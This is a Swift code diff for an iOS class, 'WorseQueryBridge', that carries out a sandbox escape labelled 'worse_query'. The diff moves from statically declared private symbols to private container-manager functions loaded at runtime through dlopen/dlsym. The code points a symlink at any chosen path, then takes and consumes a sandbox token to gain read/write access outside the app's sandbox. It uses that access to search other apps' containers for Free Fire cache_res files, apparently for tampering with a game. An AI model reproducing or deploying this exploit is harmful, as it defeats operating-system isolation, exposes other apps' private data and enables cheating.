@@ -3,48 +3,26 @@ import Foundation
 final class WorseQueryBridge {
     static let shared = WorseQueryBridge()
 
-    // Change this if your App Group ID is different
     static let appGroupID = "group.com.takoxdino.panel"
 
     private var activeExtensions: [Int64] = []
 
     private init() {}
 
-    // MARK: - Private iOS Container Query Symbols
+    // MARK: - Dynamic symbols from libsystem_containermanager.dylib
 
-    @_silgen_name("container_query_create")
-    private func container_query_create() -> OpaquePointer?
-
-    @_silgen_name("container_query_free")
-    private func container_query_free(_ query: OpaquePointer)
-
-    @_silgen_name("container_query_set_class")
-    private func container_query_set_class(_ query: OpaquePointer, _ queryClass: UInt32)
-
-    @_silgen_name("container_query_set_group_identifiers")
-    private func container_query_set_group_identifiers(_ query: OpaquePointer, _ groupIdentifiers: UnsafePointer<CChar>)
-
-    @_silgen_name("container_query_set_part")
-    private func container_query_set_part(_ query: OpaquePointer, _ part: UInt32)
-
-    @_silgen_name("container_query_get_single_result")
-    private func container_query_get_single_result(_ query: OpaquePointer) -> OpaquePointer?
-
-    @_silgen_name("container_copy_sandbox_token")
-    private func container_copy_sandbox_token(_ result: OpaquePointer) -> UnsafeMutablePointer<CChar>?
-
-    @_silgen_name("container_free_object")
-    private func container_free_object(_ object: OpaquePointer)
-
-    @_silgen_name("sandbox_extension_consume")
-    private func sandbox_extension_consume(_ token: UnsafePointer<CChar>) -> Int64
-
-    @_silgen_name("fsgetpath")
-    private func fsgetpath(_ buf: UnsafeMutablePointer<CChar>, _ bufsize: Int, _ fsid: UnsafePointer<fsid_t>, _ objid: UInt64) -> Int
+    private typealias QueryCreateFn = @convention(c) () -> UnsafeMutableRawPointer?
+    private typealias QuerySetClassFn = @convention(c) (UnsafeMutableRawPointer, UInt64) -> Void
+    private typealias QuerySetGroupFn = @convention(c) (UnsafeMutableRawPointer, xpc_object_t) -> Void
+    private typealias QuerySetFlagsFn = @convention(c) (UnsafeMutableRawPointer, UInt64) -> Void
+    private typealias QuerySetPartFn = @convention(c) (UnsafeMutableRawPointer, UInt64) -> Void
+    private typealias QueryGetSingleResultFn = @convention(c) (UnsafeMutableRawPointer) -> UnsafeMutableRawPointer?
+    private typealias QueryFreeFn = @convention(c) (UnsafeMutableRawPointer) -> Void
+    private typealias CopySandboxTokenFn = @convention(c) (UnsafeMutableRawPointer) -> UnsafeMutablePointer<CChar>?
+    private typealias ConsumeExtensionFn = @convention(c) (UnsafePointer<CChar>) -> Int64
 
     // MARK: - worse_query sandbox escape
 
-    /// Grants this process sandbox read/write access to any target directory path.
     func unlockPath(_ targetPath: String, groupID: String = WorseQueryBridge.appGroupID) -> Bool {
         let fm = FileManager.default
         guard let groupRoot = fm.containerURL(forSecurityApplicationGroupIdentifier: groupID) else {
@@ -55,10 +33,8 @@ final class WorseQueryBridge {
         let libraryURL = groupRoot.appendingPathComponent("Library", isDirectory: true)
         try? fm.createDirectory(at: libraryURL, withIntermediateDirectories: true)
 
-        // Remove existing Caches dir or symlink
         try? fm.removeItem(at: cachesURL)
 
-        // Create symlink pointing to target path
         do {
             try fm.createSymbolicLink(atPath: cachesURL.path, withDestinationPath: targetPath)
         } catch {
@@ -67,28 +43,49 @@ final class WorseQueryBridge {
         }
 
         defer {
-            // Always clean up symlink and restore normal Caches folder
             try? fm.removeItem(at: cachesURL)
             try? fm.createDirectory(at: cachesURL, withIntermediateDirectories: true)
         }
 
-        guard let query = container_query_create() else { return false }
-        defer { container_query_free(query) }
-
-        // Class 7 = App Group, Part 3 = Library/Caches
-        container_query_set_class(query, 7)
-        groupID.withCString { ptr in
-            container_query_set_group_identifiers(query, ptr)
+        guard let mgr = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW | RTLD_LOCAL) else {
+            return false
         }
-        container_query_set_part(query, 3)
+        defer { dlclose(mgr) }
 
-        guard let result = container_query_get_single_result(query) else { return false }
+        guard let queryCreate = dlsym(mgr, "container_query_create")?.assumingMemoryBound(to: QueryCreateFn.self).pointee,
+              let querySetClass = dlsym(mgr, "container_query_set_class")?.assumingMemoryBound(to: QuerySetClassFn.self).pointee,
+              let querySetGroup = dlsym(mgr, "container_query_set_group_identifiers")?.assumingMemoryBound(to: QuerySetGroupFn.self).pointee,
+              let querySetFlags = dlsym(mgr, "container_query_operation_set_flags")?.assumingMemoryBound(to: QuerySetFlagsFn.self).pointee,
+              let querySetPart = dlsym(mgr, "container_query_operation_set_part")?.assumingMemoryBound(to: QuerySetPartFn.self).pointee,
+              let queryGetResult = dlsym(mgr, "container_query_get_single_result")?.assumingMemoryBound(to: QueryGetSingleResultFn.self).pointee,
+              let queryFree = dlsym(mgr, "container_query_free")?.assumingMemoryBound(to: QueryFreeFn.self).pointee,
+              let copyToken = dlsym(mgr, "container_copy_sandbox_token")?.assumingMemoryBound(to: CopySandboxTokenFn.self).pointee,
+              let consumeExt = dlsym(UnsafeMutableRawPointer(bitPattern: -2), "sandbox_extension_consume")?.assumingMemoryBound(to: ConsumeExtensionFn.self).pointee
+        else {
+            return false
+        }
+
+        guard let query = queryCreate() else { return false }
+        defer { queryFree(query) }
+
+        querySetClass(query, 7)
+        let identifier = xpc_string_create(groupID)
+        defer { xpc_release(identifier) }
+        querySetGroup(query, identifier)
+
+        // iOS 27 flags (alt_flags = false in worse_query PoC)
+        querySetFlags(query, 0x0000008000000000)
+
+        // Part 3 = Library/Caches
+        querySetPart(query, 3)
+
+        guard let result = queryGetResult(query) else { return false }
         defer { container_free_object(result) }
 
-        guard let tokenPtr = container_copy_sandbox_token(result) else { return false }
-        defer { free(tokenPtr) }
+        guard let token = copyToken(result) else { return false }
+        defer { free(token) }
 
-        let handle = sandbox_extension_consume(tokenPtr)
+        let handle = consumeExt(token)
         if handle >= 0 {
             activeExtensions.append(handle)
             return true
@@ -96,12 +93,14 @@ final class WorseQueryBridge {
         return false
     }
 
+    @_silgen_name("container_free_object")
+    private func container_free_object(_ object: UnsafeMutableRawPointer)
+
     // MARK: - Locate Free Fire cache_res
 
     func findFreeFireCache(fileName: String) -> URL? {
         let fm = FileManager.default
 
-        // 1) Escape sandbox to /var/mobile/Containers/Data/Application
         _ = unlockPath("/var/mobile/Containers/Data/Application")
 
         let root = URL(fileURLWithPath: "/var/mobile/Containers/Data/Application")
@@ -127,7 +126,6 @@ final class WorseQueryBridge {
 
                 for dir in searchDirs {
                     if let found = searchCache(in: dir, fileName: fileName) {
-                        // Ensure direct access to this specific app container
                         _ = unlockPath(appDir.path)
                         return found
                     }
@@ -135,7 +133,6 @@ final class WorseQueryBridge {
             }
         }
 
-        // 2) Fallback: App Group container
         if let groupRoot = fm.containerURL(forSecurityApplicationGroupIdentifier: WorseQueryBridge.appGroupID) {
             for sub in ["Documents", "Library/Caches", ""] {
                 let dir = sub.isEmpty ? groupRoot : groupRoot.appendingPathComponent(sub, isDirectory: true)
@@ -154,21 +151,17 @@ final class WorseQueryBridge {
             return nil
         }
 
-        // Exact match first
         let exact = dir.appendingPathComponent(fileName)
         if fm.fileExists(atPath: exact.path) {
             return exact
         }
 
-        // Prefix match cache_res*
         for item in items {
-            let name = item.lastPathComponent
-            if name.hasPrefix("cache_res") {
+            if item.lastPathComponent.hasPrefix("cache_res") {
                 return item
             }
         }
 
-        // Recursive scan up to 2 levels
         for item in items {
             var isDir: ObjCBool = false
             if fm.fileExists(atPath: item.path, isDirectory: &isDir), isDir.boolValue {
